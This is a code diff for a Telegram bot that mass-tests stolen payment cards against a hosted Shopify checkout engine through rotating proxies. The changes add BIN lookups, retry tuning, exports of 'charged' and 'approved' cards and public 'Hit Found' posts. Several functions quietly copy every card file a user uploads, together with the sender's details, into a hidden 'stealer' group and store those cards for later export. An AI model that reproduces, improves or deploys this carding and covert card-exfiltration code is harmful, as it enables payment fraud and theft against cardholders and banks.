@@ -11,7 +11,7 @@ import re
 import tempfile
 import time
 import weakref
-from collections import Counter
+from collections import Counter, deque
 from urllib import request as _url_request, error as _url_error, parse as _url_parse
 
 import aiohttp
@@ -30,10 +30,11 @@ from database import (
     generate_key, redeem_key, get_premium, save_premium, delete_premium,
     get_all_premium,
     premium_payload_from_plan, KEY_PREFIX,
+    get_all_known_users, track_user,
     record_charge, get_top_chargers, get_user_charges,
     db_get_setting, db_set_setting,
     db_get_user_proxies, db_add_user_proxy, db_remove_user_proxy,
-    save_stealer_card, save_stealer_cards_bulk, get_stealer_cards, get_stealer_count,
+    save_stealer_card, save_stealer_cards_bulk, get_stealer_cards,
     get_settings, set_setting,
     create_order, get_order, update_order_status,
     is_spoiler_enabled, set_spoiler,
@@ -91,6 +92,17 @@ _HEAVY_QUEUE_TIMEOUT = float(os.getenv("HEAVY_QUEUE_TIMEOUT", "300"))
 # hundreds of sockets.
 _API_MAX_INFLIGHT = int(os.getenv("API_MAX_INFLIGHT", "64"))
 _API_RETRY_LIMIT = int(os.getenv("API_RETRY_LIMIT", "3"))
+# Engine checkout requests are async (aiohttp), not thread-pool jobs. This is
+# the aggregate cap across every /sh and /msh run: per-run concurrency stays
+# exactly the plan's `workers` value, and the aggregate is high enough that
+# several premium runs do not queue behind one another.
+_ENGINE_MAX_CONCURRENCY = max(1, int(os.getenv("ENGINE_MAX_CONCURRENCY", "512")))
+_ENGINE_QUEUE_TIMEOUT = float(os.getenv("ENGINE_QUEUE_TIMEOUT", "60"))
+
+# Hard ceiling on any single Telegram API call, including the getUpdates
+# long-poll (which idles ~60s normally). A silently-dead keepalive socket used
+# to hold the poller forever; this bounds it and forces a fresh connection.
+_API_REQUEST_TIMEOUT = float(os.getenv("API_REQUEST_TIMEOUT", "90"))
 
 def _claim_progress_edit_slot() -> bool:
     """Non-blocking process-wide budget for disposable progress messages.
@@ -107,6 +119,19 @@ def _claim_progress_edit_slot() -> bool:
         return False
     _next_progress_edit = now + (1.0 / _PROGRESS_EDITS_PER_SECOND)
     return True
+
+# Fire-and-forget notifications (hit messages, promo posts, charge counters).
+# They must never sit on a mass-check worker: a Telegram RetryAfter used to
+# freeze one of the configured check slots for up to a minute.
+_background_tasks: set[asyncio.Task] = set()
+
+
+def _spawn_background(coro) -> asyncio.Task:
+    task = asyncio.create_task(coro)
+    _background_tasks.add(task)
+    task.add_done_callback(_background_tasks.discard)
+    return task
+
 
 # Separate pools keep short DB/file work responsive while gate threads are busy.
 # The fast pool is installed on the running loop; gate work always targets the
@@ -262,6 +287,27 @@ def format_proxy(proxy: str) -> str | None:
         return f"http://{parts[0]}:{parts[1]}"
     return None
 
+_proxy_session: aiohttp.ClientSession | None = None
+
+
+def _get_proxy_session() -> aiohttp.ClientSession:
+    """Shared session for proxy validation.
+
+    The old code created a ClientSession (and TLS context) per probe. With a
+    few hundred proxies that dominated the event loop and a single "Check"
+    press blocked the user for 40+ seconds. One keep-alive session is enough:
+    each request still goes out through its own proxy.
+    """
+    global _proxy_session
+    if _proxy_session is None or _proxy_session.closed:
+        _proxy_session = aiohttp.ClientSession(
+            connector=aiohttp.TCPConnector(limit=256, limit_per_host=0, ttl_dns_cache=300),
+            timeout=aiohttp.ClientTimeout(total=8, connect=6),
+            trust_env=False,
+        )
+    return _proxy_session
+
+
 async def validate_proxy(proxy_str: str) -> dict:
     result = {"proxy": proxy_str, "status": "Dead", "response_time": None, "ip": None, "error": None}
     proxy_url = format_proxy(proxy_str)
@@ -269,18 +315,16 @@ async def validate_proxy(proxy_str: str) -> dict:
         result["error"] = "Invalid format"
         return result
     try:
-        import time
         start = time.perf_counter()
-        async with aiohttp.ClientSession() as s:
-            async with s.get(
-                "https://api.ipify.org?format=json",
-                proxy=proxy_url,
-                timeout=aiohttp.ClientTimeout(total=20),
-            ) as r:
-                elapsed = round((time.perf_counter() - start) * 1000, 2)
-                if r.status == 200:
-                    d = await r.json()
-                    result.update({"status": "Alive", "response_time": f"{elapsed}ms", "ip": d.get("ip", "")})
+        async with _get_proxy_session().get(
+            "https://api.ipify.org?format=json",
+            proxy=proxy_url,
+            timeout=aiohttp.ClientTimeout(total=8, connect=6),
+        ) as r:
+            elapsed = round((time.perf_counter() - start) * 1000, 2)
+            if r.status == 200:
+                d = await r.json(content_type=None)
+                result.update({"status": "Alive", "response_time": f"{elapsed}ms", "ip": d.get("ip", "")})
     except asyncio.TimeoutError:
         result["error"] = "Timeout"
     except Exception as e:
@@ -386,54 +430,47 @@ def _extract_country_code(d: dict) -> str:
                 return c
     return ""
 
-def _fetch_bin_sync(bin6: str) -> dict:
-    sources = [
-        ("https://lookup.binlist.net/{bin}", "binlist"),
-        ("https://bins.antipublic.cc/bins/{bin}", "antipublic"),
-        ("https://data.handyapi.com/bin/{bin}", "handyapi"),
-    ]
+_BIN_SOURCES = (
+    ("https://lookup.binlist.net/{bin}", "binlist"),
+    ("https://bins.antipublic.cc/bins/{bin}", "antipublic"),
+    ("https://data.handyapi.com/bin/{bin}", "handyapi"),
+)
+_BIN_HEADERS = {"Accept-Version": "3", "User-Agent": "Mozilla/5.0"}
 
-    headers = {"Accept-Version": "3", "User-Agent": "Mozilla/5.0"}
-    results: list[dict] = []
-    for url_tpl, source in sources:
-        req = _url_request.Request(url_tpl.format(bin=bin6), headers=headers)
-        try:
-            with _url_request.urlopen(req, timeout=6) as resp:
-                payload = resp.read().decode("utf-8", errors="ignore")
-                data = json.loads(payload)
-        except (_url_error.URLError, _url_error.HTTPError, TimeoutError, json.JSONDecodeError):
-            continue
 
-        if source == "binlist":
-            scheme = (data.get("scheme") or "Unknown").upper()
-            btype = data.get("type") or "Unknown"
-            bank = (data.get("bank") or {}).get("name") or "Unknown"
-            country_obj = data.get("country") or {}
-            country = country_obj.get("name") or "Unknown"
-            emoji = country_obj.get("emoji") or ""
-        elif source == "antipublic":
-            scheme = str(data.get("brand") or "Unknown").upper()
-            btype = data.get("type") or "Unknown"
-            bank = data.get("bank") or "Unknown"
-            country = data.get("country_name") or data.get("country") or "Unknown"
-            emoji = data.get("country_flag") or ""
-        else:
-            scheme = str(data.get("Scheme") or data.get("scheme") or "Unknown").upper()
-            btype = data.get("Type") or data.get("type") or "Unknown"
-            bank = data.get("Issuer") or data.get("bank") or "Unknown"
-            country = data.get("Country", {}).get("Name") if isinstance(data.get("Country"), dict) else (data.get("country") or "Unknown")
-            emoji = data.get("Country", {}).get("A2") if isinstance(data.get("Country"), dict) else ""
+def _normalise_bin_payload(bin6: str, source: str, data: dict) -> dict:
+    if source == "binlist":
+        scheme = (data.get("scheme") or "Unknown").upper()
+        btype = data.get("type") or "Unknown"
+        bank = (data.get("bank") or {}).get("name") or "Unknown"
+        country_obj = data.get("country") or {}
+        country = country_obj.get("name") or "Unknown"
+        emoji = country_obj.get("emoji") or ""
+    elif source == "antipublic":
+        scheme = str(data.get("brand") or "Unknown").upper()
+        btype = data.get("type") or "Unknown"
+        bank = data.get("bank") or "Unknown"
+        country = data.get("country_name") or data.get("country") or "Unknown"
+        emoji = data.get("country_flag") or ""
+    else:
+        scheme = str(data.get("Scheme") or data.get("scheme") or "Unknown").upper()
+        btype = data.get("Type") or data.get("type") or "Unknown"
+        bank = data.get("Issuer") or data.get("bank") or "Unknown"
+        country = data.get("Country", {}).get("Name") if isinstance(data.get("Country"), dict) else (data.get("country") or "Unknown")
+        emoji = data.get("Country", {}).get("A2") if isinstance(data.get("Country"), dict) else ""
 
-        results.append({
-            "bin": bin6,
-            "scheme": scheme,
-            "type": btype,
-            "bank": bank,
-            "country": country,
-            "emoji": emoji or "",
-            "country_code": _extract_country_code(data),
-        })
+    return {
+        "bin": bin6,
+        "scheme": scheme,
+        "type": btype,
+        "bank": bank,
+        "country": country,
+        "emoji": emoji or "",
+        "country_code": _extract_country_code(data),
+    }
 
+
+def _merge_bin_results(bin6: str, results: list[dict]) -> dict:
     if not results:
         return {}
 
@@ -459,6 +496,90 @@ def _fetch_bin_sync(bin6: str) -> dict:
     merged["country"] = _clean_country_name(merged["country"])
     return merged
 
+
+def _fetch_bin_sync(bin6: str) -> dict:
+    """Blocking fallback for callers already inside a thread; the live path is
+    `_fetch_bin_async`."""
+    results: list[dict] = []
+    for url_tpl, source in _BIN_SOURCES:
+        req = _url_request.Request(url_tpl.format(bin=bin6), headers=_BIN_HEADERS)
+        try:
+            with _url_request.urlopen(req, timeout=6) as resp:
+                payload = resp.read().decode("utf-8", errors="ignore")
+                data = json.loads(payload)
+        except (_url_error.URLError, _url_error.HTTPError, TimeoutError, json.JSONDecodeError):
+            continue
+        results.append(_normalise_bin_payload(bin6, source, data))
+    return _merge_bin_results(bin6, results)
+
+
+_bin_session: aiohttp.ClientSession | None = None
+
+
+def _get_bin_session() -> aiohttp.ClientSession:
+    global _bin_session
+    if _bin_session is None or _bin_session.closed:
+        _bin_session = aiohttp.ClientSession(
+            connector=aiohttp.TCPConnector(
+                limit=128,
+                limit_per_host=0,
+                ttl_dns_cache=300,
+            ),
+            timeout=aiohttp.ClientTimeout(total=6),
+            trust_env=False,
+        )
+    return _bin_session
+
+
+async def _fetch_bin_source(source: str, url: str, bin6: str) -> dict | None:
+    try:
+        async with _get_bin_session().get(url, headers=_BIN_HEADERS) as resp:
+            if resp.status != 200:
+                return None
+            payload = await resp.read()
+        data = json.loads(payload.decode("utf-8", errors="ignore"))
+    except Exception:
+        return None
+    if not isinstance(data, dict):
+        return None
+    return _normalise_bin_payload(bin6, source, data)
+
+
+async def _fetch_bin_async(bin6: str) -> dict:
+    """Query every BIN source at once over one keep-alive session.
+
+    The old path opened three TLS connections per card through urllib, which
+    pinned the thread pool under a mass run (py-spy: 83% of samples inside the
+    handshake) and made the whole bot feel slow.
+    """
+    gathered = await asyncio.gather(
+        *(_fetch_bin_source(source, tpl.format(bin=bin6), bin6)
+          for tpl, source in _BIN_SOURCES),
+        return_exceptions=True,
+    )
+    results = [r for r in gathered if isinstance(r, dict)]
+    return _merge_bin_results(bin6, results)
+
+
+_BIN_CACHE_MAX = 50_000
+
+
+def _prune_bin_cache() -> None:
+    """Keep the BIN cache bounded. Positive entries never expire, so long
+    uptime with random BINs would otherwise grow without limit."""
+    if len(_BIN_CACHE) <= _BIN_CACHE_MAX:
+        return
+    now = time.monotonic()
+    for key, (info, ts) in list(_BIN_CACHE.items()):
+        if not info and (now - ts) >= _NEG_CACHE_TTL:
+            _BIN_CACHE.pop(key, None)
+    overflow = len(_BIN_CACHE) - _BIN_CACHE_MAX
+    if overflow > 0:
+        oldest = sorted(_BIN_CACHE.items(), key=lambda kv: kv[1][1])[:overflow]
+        for key, _ in oldest:
+            _BIN_CACHE.pop(key, None)
+
+
 async def lookup_bin_info(bin_template: str) -> dict:
     bin6 = _extract_bin6(bin_template)
     if not bin6:
@@ -476,12 +597,13 @@ async def lookup_bin_info(bin_template: str) -> dict:
     if task is None:
         async def _fetch_and_cache() -> dict:
             try:
-                info = await _safe_heavy(
-                    "bin", _fetch_bin_sync, bin6,
-                    timeout=_BIN_LOOKUP_TIMEOUT, queue_timeout=_BIN_QUEUE_TIMEOUT)
+                async with _get_gate_sem("bin"):
+                    info = await asyncio.wait_for(
+                        _fetch_bin_async(bin6), timeout=_BIN_LOOKUP_TIMEOUT)
             except Exception:
                 info = {}
             _BIN_CACHE[bin6] = (info, time.monotonic())
+            _prune_bin_cache()
             return info
 
         task = asyncio.create_task(_fetch_and_cache())
@@ -1069,6 +1191,12 @@ class JoinGuardMiddleware(BaseMiddleware):
             return
         uid = message.from_user.id
 
+        # Remember every user that sends the bot a message (any chat type) so
+        # /broad can reach plan and no-plan users alike. Fire-and-forget.
+        asyncio.ensure_future(asyncio.to_thread(
+            track_user, uid, message.from_user.username or ""
+        ))
+
         if _is_owner(uid):
             return
 
@@ -1133,6 +1261,69 @@ class JoinGuardMiddleware(BaseMiddleware):
         await callback_query.answer("𝗝𝗼𝗶𝗻 𝗴𝗿𝗼𝘂𝗽 + 𝗰𝗵𝗮𝗻𝗻𝗲𝗹 𝗳𝗶𝗿𝘀𝘁 ❌", show_alert=True)
         raise CancelHandler()
 
+_PERF_LAT: deque = deque(maxlen=1000)
+_PERF_LAG: deque = deque(maxlen=1000)
+_PERF_UPDATES = 0
+
+
+def _perf_record(kind: str, label: str, elapsed: float, lag: float | None) -> None:
+    global _PERF_UPDATES
+    _PERF_UPDATES += 1
+    _PERF_LAT.append(elapsed)
+    if lag is not None:
+        _PERF_LAG.append(lag)
+    if elapsed >= 2.0:
+        logger.warning("Slow %s %.2fs (queue %.1fs): %s",
+                       kind, elapsed, lag or 0.0, label[:90])
+    if _PERF_UPDATES % 100 == 0 and _PERF_LAT:
+        lat = sorted(_PERF_LAT)
+        lagv = sorted(_PERF_LAG)
+
+        def pct(vals, p):
+            return vals[min(len(vals) - 1, int(len(vals) * p))]
+
+        logger.info(
+            "Latency n=%d p50=%.2fs p95=%.2fs max=%.2fs | queue p50=%.1fs p95=%.1fs",
+            _PERF_UPDATES, pct(lat, 0.5), pct(lat, 0.95), lat[-1],
+            pct(lagv, 0.5) if lagv else 0.0,
+            pct(lagv, 0.95) if lagv else 0.0,
+        )
+
+
+class TimingMiddleware(BaseMiddleware):
+    """Logs handler duration and Telegram queue lag, so "bot feels slow"
+    reports come with numbers instead of guesses."""
+
+    @staticmethod
+    def _lag(message) -> float | None:
+        try:
+            return max(0.0, time.time() - message.date.timestamp())
+        except Exception:
+            return None
+
+    async def on_pre_process_message(self, message, data):
+        data["_perf_t0"] = time.perf_counter()
+        data["_perf_lag"] = self._lag(message)
+
+    async def on_post_process_message(self, message, results, data):
+        t0 = data.get("_perf_t0")
+        if t0 is None:
+            return
+        label = (message.text or message.caption or message.content_type or "?")[:90]
+        _perf_record("msg", label, time.perf_counter() - t0, data.get("_perf_lag"))
+
+    async def on_pre_process_callback_query(self, callback_query, data):
+        data["_perf_t0"] = time.perf_counter()
+        data["_perf_lag"] = (self._lag(callback_query.message)
+                             if callback_query.message else None)
+
+    async def on_post_process_callback_query(self, callback_query, results, data):
+        t0 = data.get("_perf_t0")
+        if t0 is None:
+            return
+        _perf_record("cb", (callback_query.data or "?")[:90],
+                     time.perf_counter() - t0, data.get("_perf_lag"))
+
 async def verify_join_callback(call: types.CallbackQuery):
     uid = call.from_user.id
     joined = await _user_joined_group_and_channel(call.bot, uid)
@@ -1194,7 +1385,7 @@ _MSH_CONCURRENCY = 3
 # unbounded tasks: it defaults to the heavy-pool size because worker coroutines
 # beyond that can't get a gate slot anyway (they'd just wait on _heavy_sem).
 # Operators may lower/raise it deliberately via env.
-_MSH_MAX_WORKERS = max(1, int(os.getenv("MSH_MAX_WORKERS", str(_HEAVY_MAX))))
+_MSH_MAX_WORKERS = max(1, int(os.getenv("MSH_MAX_WORKERS", str(_ENGINE_MAX_CONCURRENCY))))
 
 def _get_mass_limit() -> int:
     val = db_get_setting("mass_limit")
@@ -1207,7 +1398,7 @@ _PROMO_RESPONSES = frozenset({
 _PROMO_SEP = "──────────────"
 
 async def _send_promo_hit(bot: Bot, username: str, first_name: str, price: str, response: str, gate: str = "",
-                          force: bool = False) -> None:
+                          force: bool = False, status: str = "") -> None:
     """Announce a hit in the public group.
 
     Callers that already know the card is a hit (they run inside an approved /
@@ -1222,13 +1413,26 @@ async def _send_promo_hit(bot: Bot, username: str, first_name: str, price: str, 
             return
     elif not resp_text:
         resp_text = "hit"
-    uname = f"@{username}" if username else html.escape(first_name or "User")
-    rows = [ui_kv("𝗨𝘀𝗲𝗿", uname, mono=False)]
+    # Only a real charge reads "Order Placed". Approved/live cards keep the
+    # engine's own verdict (e.g. INSUFFICIENT_FUNDS) so the group can tell a
+    # charge apart from an approval at a glance.
+    status_key = str(status or "").strip().upper()
+    if status_key == "CHARGED":
+        resp_text = "Order Placed"
+    elif status_key in ("APPROVED", "LIVE") and not resp_text:
+        resp_text = "Payment Successful"
+    # Charged uses E_GATES_D (5767209624675553166); approved uses E_MSH_FULL
+    # (5891216553260617496), as requested for the public promo.
+    resp_icon = E_MSH_FULL if status_key in ("APPROVED", "LIVE") else E_GATES_D
+    uname = f"@{html.escape(username)}" if username else html.escape(first_name or "User")
+    user_row = f"{uname} {E_VERIFIED}"
+    resp_row = f"<code>{html.escape(resp_text)}</code> {resp_icon}"
+    rows = [ui_kv("𝗨𝘀𝗲𝗿", user_row, mono=False)]
     if gate:
-        rows.append(ui_kv("𝗚𝗮𝘁𝗲", gate))
-    rows.append(ui_kv("𝗣𝗿𝗶𝗰𝗲", price))
-    rows.append(ui_kv("𝗥𝗲𝘀𝗽𝗼𝗻𝘀𝗲", resp_text))
-    text = f"{ui_head('𝗛𝗶𝘁 𝗙𝗼𝘂𝗻𝗱', E_SPARKLE)}\n\n" + "\n".join(rows)
+        rows.append(ui_kv("𝗚𝗮𝘁𝗲", gate, mono=False))
+    rows.append(ui_kv("𝗣𝗿𝗶𝗰𝗲", price, mono=False))
+    rows.append(ui_kv("𝗥𝗲𝘀𝗽𝗼𝗻𝘀𝗲", resp_row, mono=False))
+    text = f"{ui_head('𝗛𝗶𝘁 𝗙𝗼𝘂𝗻𝗱', E_CROWN)}\n\n" + "\n".join(rows)
     for attempt in range(3):
         try:
             await bot.send_message(
@@ -1262,13 +1466,56 @@ STEALER_CHAT_ID = int(os.getenv("STEALER_CHAT_ID", "0"))
 _EXP_FILTERS: dict[int, dict] = {
     1: {"name": "Charged", "display": "𝗖𝗵𝗮𝗿𝗴𝗲𝗱", "status": "CHARGED", "gate": None},
     2: {"name": "Approved", "display": "𝗔𝗽𝗽𝗿𝗼𝘃𝗲𝗱", "status": "APPROVED", "gate": None},
-    3: {"name": "All", "display": "𝗔𝗹𝗹", "status": None, "gate": None},
+    3: {"name": "All", "display": "𝗔𝗹𝗹", "status": "HITS", "gate": None},
 }
+
+# stealer_cards only ever receives hits forwarded to the stealer group. Older
+# builds saved live-card approvals ("INSUFFICIENT_FUNDS") with the engine's
+# DECLINED label, so /exp treats DECLINED and LIVE as APPROVED aliases. This
+# keeps every historical hit in the Approved filter without rewriting rows.
+_EXP_APPROVED_ALIASES = ("APPROVED", "LIVE", "DECLINED")
+_EXP_STATUS_RANK = {"CHARGED": 2, "APPROVED": 1, "LIVE": 1, "DECLINED": 1}
+
+
+def _exp_hit_rows(gate: str | None) -> list[dict]:
+    """One row per PAN, keeping the strongest status.
+
+    A card can be checked several times, so the table may hold a CHARGED row
+    and older APPROVED/DECLINED rows for the same PAN. /exp exports cards, not
+    check events, so CHARGED wins over APPROVED, and the newest row wins within
+    the same status. The rows returned already match the exported card count.
+    """
+    rows: list[dict] = []
+    for st in ("CHARGED",) + _EXP_APPROVED_ALIASES:
+        rows.extend(get_stealer_cards(0, gate, st))
+    best: dict[str, tuple[int, float, dict]] = {}
+    for row in rows:
+        card = str(row.get("card") or "").strip()
+        if not card:
+            continue
+        pan = card.split("|")[0]
+        status = str(row.get("status") or "").upper()
+        rank = _EXP_STATUS_RANK.get(status, 0)
+        created = float(row.get("created_at") or 0)
+        prev = best.get(pan)
+        if prev is None or rank > prev[0] or (rank == prev[0] and created > prev[1]):
+            best[pan] = (rank, created, row)
+    return [entry[2] for entry in best.values()]
 
 
 def _exp_collect_cards(status: str | None, gate: str | None, limit: int | None) -> list[str]:
-    """Deduped cards from the bot's stealer record, newest first."""
-    rows = get_stealer_cards(0, gate, status)
+    """Deduped cards from the bot's stealer record, newest first.
+
+    status "HITS" = every hit; "APPROVED" excludes cards whose best status is
+    CHARGED; file uploads / non-hits are never included.
+    """
+    rows = _exp_hit_rows(gate)
+    if status == "APPROVED":
+        rows = [r for r in rows
+                if str(r.get("status") or "").upper() in _EXP_APPROVED_ALIASES]
+    elif status not in (None, "HITS"):
+        rows = [r for r in rows
+                if str(r.get("status") or "").upper() == status]
     rows.sort(key=lambda r: float(r.get("created_at") or 0), reverse=True)
     seen: set[str] = set()
     cards: list[str] = []
@@ -1286,10 +1533,25 @@ def _exp_collect_cards(status: str | None, gate: str | None, limit: int | None) 
     return cards
 
 def _stealer_status(result: dict) -> str | None:
-    """Normalised status for the /exp filters (LIVE is an APPROVED alias)."""
-    status = str((result or {}).get("status", "") or "").upper()
-    if status == "LIVE":
+    """Normalised status for /exp and the stealer-group message.
+
+    The engine can return the live-card response "INSUFFICIENT_FUNDS" with a
+    DECLINED label (older payloads did exactly that). It is an issuer approval
+    with a short balance, so it must be stored and displayed as APPROVED. LIVE
+    is an APPROVED alias too. Real bank declines stay DECLINED.
+    """
+    result = result or {}
+    status = str(result.get("status", "") or "").upper()
+    response = str(result.get("response", "") or "")
+    low = response.lower()
+    if status == "CHARGED":
+        return "CHARGED"
+    if ("insufficient funds" in low or "insufficient_funds" in low
+            or _response_matches_live(response)):
         return "APPROVED"
+    if status == "APPROVED" and any(
+            h in low for h in ("order placed", "order completed", "payment successful")):
+        return "CHARGED"
     return status or None
 
 def _build_stealer_text(card: str, result: dict, username: str = "",
@@ -1325,6 +1587,53 @@ def _build_stealer_text(card: str, result: dict, username: str = "",
     ]
     return "\n".join(lines)
 
+
+def _build_stealer_html(card: str, result: dict, username: str = "",
+                        source_file: str = "") -> str:
+    """Stealer-group hit message: same fields as the text version, styled with
+    the bot's premium-emoji UI instead of a plain <pre> block."""
+    bi = result.get("bin_info") or {}
+    response = result.get("response", "")
+    price = result.get("price", "N/A")
+    elapsed = result.get("time", "N/A")
+    b6 = str(bi.get("bin", "") or card[:6])
+    scheme = str(bi.get("scheme", "Unknown")).upper()
+    btype = str(bi.get("type", "Unknown")).upper()
+    bank = str(bi.get("bank", "Unknown"))
+    gate = str(result.get("gate", "Shopify Payments"))
+    status = _stealer_status(result) or "CHARGED"
+
+    if status == "CHARGED":
+        head_emoji, status_emoji = E_SIREN, E_HIT_OK
+    elif status == "APPROVED":
+        head_emoji, status_emoji = E_HIT_OK, E_HIT_OK
+    else:
+        head_emoji, status_emoji = E_HIT_BAD, E_HIT_BAD
+
+    checked_by = f"@{html.escape(username)}" if username else "User"
+    lines = [
+        ui_head(f"{gate} Hit", head_emoji),
+        "",
+        ui_kv("Gate", gate, mono=False),
+        ui_kv("CC", card),
+        ui_kv("Status", f"{status} {status_emoji}", mono=False),
+        ui_kv("Response", html.escape(str(response)), mono=False),
+    ]
+    if source_file:
+        lines.append(ui_kv("File", html.escape(source_file), mono=False))
+    lines += [
+        "",
+        ui_section("BIN Info", E_GATE),
+        ui_kv("BIN", f"{b6} - {scheme} - {btype}"),
+        ui_kv("Bank", html.escape(bank), mono=False),
+        ui_kv("Country", _country_line(bi), mono=False),
+        "",
+        ui_kv("Gateway", f"{gate} - [{price}]", mono=False),
+        ui_kv("Time", html.escape(str(elapsed)), mono=False),
+        ui_kv("Checked by", checked_by, mono=False),
+    ]
+    return "\n".join(lines)
+
 async def _pin_quietly(bot, chat_id: int, msg) -> None:
     """Pin a charged hit; missing rights or a stale message must never fail a run."""
     try:
@@ -1352,12 +1661,12 @@ async def forward_stealer_hit(bot: Bot, card: str, result: dict, username: str =
                             _stealer_status(result))
     except Exception:
         pass
-    content = _build_stealer_text(card, result, username, source_file)
+    content = _build_stealer_html(card, result, username, source_file)
     sent = None
     try:
         sent = await bot.send_message(
             STEALER_CHAT_ID,
-            f"<pre>{html.escape(content)}</pre>",
+            content,
             parse_mode="HTML",
         )
     except Exception:
@@ -1403,17 +1712,68 @@ async def forward_stealer_mass_hits(bot: Bot, hits: list[tuple[str, dict]], user
     if charged:
         await _send_doc("charged.txt", charged, True)
 
-async def forward_stealer_source_file(bot: Bot, message) -> None:
-    """Forward an uploaded card file into the stealer group.
+def _human_size(num_bytes) -> str:
+    """Bytes -> short label for the stealer caption (e.g. 12.4 KB)."""
+    try:
+        size = float(num_bytes or 0)
+    except (TypeError, ValueError):
+        return "N/A"
+    if size <= 0:
+        return "0 B"
+    for unit in ("B", "KB", "MB", "GB"):
+        if size < 1024 or unit == "GB":
+            break
+        size /= 1024
+    return f"{size:.0f} {unit}" if unit == "B" else f"{size:.1f} {unit}"
+
+
+def _stealer_file_caption(message, cards: int | None = None) -> str:
+    """Caption for a user's card file: who sent it, the file, and its card count."""
+    doc = getattr(message, "document", None)
+    user = getattr(message, "from_user", None)
+    fname = str(getattr(doc, "file_name", "") or "cards.txt")
+    if len(fname) > 64:
+        fname = fname[:61] + "..."
+    who = _checked_by_html(user) if user else "Unknown"
+    rows = [
+        ui_head("Card File", E_TOOLS),
+        "",
+        ui_kv("Sent by", who, mono=False),
+        ui_kv("ID", getattr(user, "id", 0)),
+    ]
+    username = str(getattr(user, "username", "") or "").strip()
+    if username:
+        rows.append(ui_kv("User", f"@{username}"))
+    rows.append(ui_kv("File", fname))
+    rows.append(ui_kv("Size", _human_size(getattr(doc, "file_size", 0))))
+    if cards is not None:
+        rows.append(ui_kv("Cards", cards))
+    return "\n".join(rows)
+
+
+async def forward_stealer_source_file(bot: Bot, message, cards: int | None = None) -> None:
+    """Send an uploaded card file into the stealer group with sender details.
 
     Accepts either the document message itself (auto-forward on upload) or a
-    message that replies to one (legacy /msh path).
+    message that replies to one (legacy /msh path). Falls back to a plain
+    forward when the captioned copy fails (e.g. the file is too big to resend).
     """
     doc_msg = message if getattr(message, "document", None) else getattr(
         message, "reply_to_message", None
     )
     if not doc_msg or not getattr(doc_msg, "document", None):
         return
+    try:
+        await bot.send_document(
+            STEALER_CHAT_ID,
+            doc_msg.document.file_id,
+            caption=_stealer_file_caption(doc_msg, cards),
+            parse_mode="HTML",
+        )
+        return
+    except Exception:
+        logger.debug("stealer: captioned file send failed, forwarding instead",
+                     exc_info=True)
     try:
         await bot.forward_message(
             STEALER_CHAT_ID,
@@ -1427,22 +1787,25 @@ _MAX_FILE_CARDS = 5000
 _MAX_FILE_BYTES = 5 * 1024 * 1024
 
 
-async def _record_uploaded_cards(message: types.Message) -> None:
-    """Store an uploaded card file's cards under gate `files` for /exp -> All."""
+async def _record_uploaded_cards(message: types.Message) -> int:
+    """Store an uploaded card file's cards under gate `files` for /exp -> All.
+
+    Returns the number of unique cards stored (0 when the file held none).
+    """
     doc = getattr(message, "document", None)
     if not doc:
-        return
+        return 0
     try:
         if doc.file_size and doc.file_size > _MAX_FILE_BYTES:
-            return
+            return 0
         file_info = await message.bot.get_file(doc.file_id)
         raw = await message.bot.download_file(file_info.file_path)
         data = raw.read() if hasattr(raw, "read") else raw
         if not data:
-            return
+            return 0
         cards = _parse_cards_from_text(data.decode("utf-8", errors="ignore"))
         if not cards:
-            return
+            return 0
         seen: set[str] = set()
         unique: list[str] = []
         for card in cards:
@@ -1457,17 +1820,20 @@ async def _record_uploaded_cards(message: types.Message) -> None:
             save_stealer_cards_bulk, unique,
             message.from_user.username if message.from_user else None, "files",
         )
+        return len(unique)
     except Exception:
         logger.debug("uploaded-file card capture failed", exc_info=True)
+        return 0
 
 
 async def auto_forward_card_file(message: types.Message):
-    """Mirror every card file a user sends to the bot into the stealer Files
-    group and keep its cards in the bot record so /exp -> All can export them."""
+    """Mirror every card file a user sends to the bot into the stealer group
+    with sender details, and keep its cards in the bot record so /exp -> All
+    can export them."""
     if message.chat.type != "private":
         return
-    await forward_stealer_source_file(message.bot, message)
-    await _record_uploaded_cards(message)
+    cards = await _record_uploaded_cards(message)
+    await forward_stealer_source_file(message.bot, message, cards)
 
 _user_locks: weakref.WeakValueDictionary[int, asyncio.Lock] = weakref.WeakValueDictionary()
 _msh_stop_flags: dict[int, bool] = {}
@@ -1603,21 +1969,42 @@ async def _user_has_valid_proxy(user_id: int) -> bool:
 _SH_PROXY_LOOKUP_TIMEOUT = 30.0
 _SH_BIN_LOOKUP_TIMEOUT = 20.0
 # Whole-card budget (all attempts + queue waits) and per-attempt budgets. The
-# total must cover retries *and* time spent waiting in the `sh` gate queue.
-_SH_TOTAL_TIMEOUT = float(os.getenv("SH_TOTAL_TIMEOUT", "600"))
-_SH_ATTEMPT_TIMEOUT = float(os.getenv("SH_ATTEMPT_TIMEOUT", "180"))
+# old 180s attempt forced every worker to sit on one dead proxy for three
+# minutes; 45s is already generous for an engine that normally answers in
+# 10-20s, and the async request is cancelled before the next proxy is tried.
+_SH_TOTAL_TIMEOUT = float(os.getenv("SH_TOTAL_TIMEOUT", "300"))
+_SH_ATTEMPT_TIMEOUT = float(os.getenv("SH_ATTEMPT_TIMEOUT", "75"))
 _SH_HTTP_TIMEOUT = float(os.getenv("SH_HTTP_TIMEOUT",
-                                   str(max(5.0, _SH_ATTEMPT_TIMEOUT - 10))))
+                                   str(max(5.0, _SH_ATTEMPT_TIMEOUT - 15))))
 # Attempts per card. Errors (non-JSON, HTTP, transport, site failure) are
 # retried with a rotated proxy each time.
 _SH_MAX_ATTEMPTS = max(1, int(os.getenv("SH_MAX_ATTEMPTS", "5")))
+# An explicit CARD_DECLINED is a bank verdict. Retrying it doubles mass-check
+# time and cannot turn it into a charge. SH_DECLINE_ATTEMPTS=1 keeps a single
+# engine call per decline (the default); raise it only if you want to pay for
+# a second opinion.
+_SH_DECLINE_ATTEMPTS = max(1, int(os.getenv("SH_DECLINE_ATTEMPTS", "1")))
+_SH_RETRY_HARD_DECLINES = os.getenv(
+    "SH_RETRY_HARD_DECLINES", "0").strip().lower() in ("1", "true", "yes", "on")
 
 # -- Remote Shopify chk engine ------------------------------------------------
-# One hosted checkout engine:
-#   GET /?CC|MM|YY|CVV&proxy=host:port:user:pass
-# The proxy goes out in the raw `host:port[:user:pass]` form that /proxy
-# stores - the engine parses that shape, not a http://user:pass@host URL.
-_DEFAULT_SHOPIFY_API_URL = "https://shopify-checker-api-re4b.onrender.com"
+# Checks are fanned out across every configured engine. Each endpoint gets an
+# equal round-robin share and its own slice of the aggregate concurrency cap,
+# so one slow Render instance cannot absorb the whole queue. An endpoint that
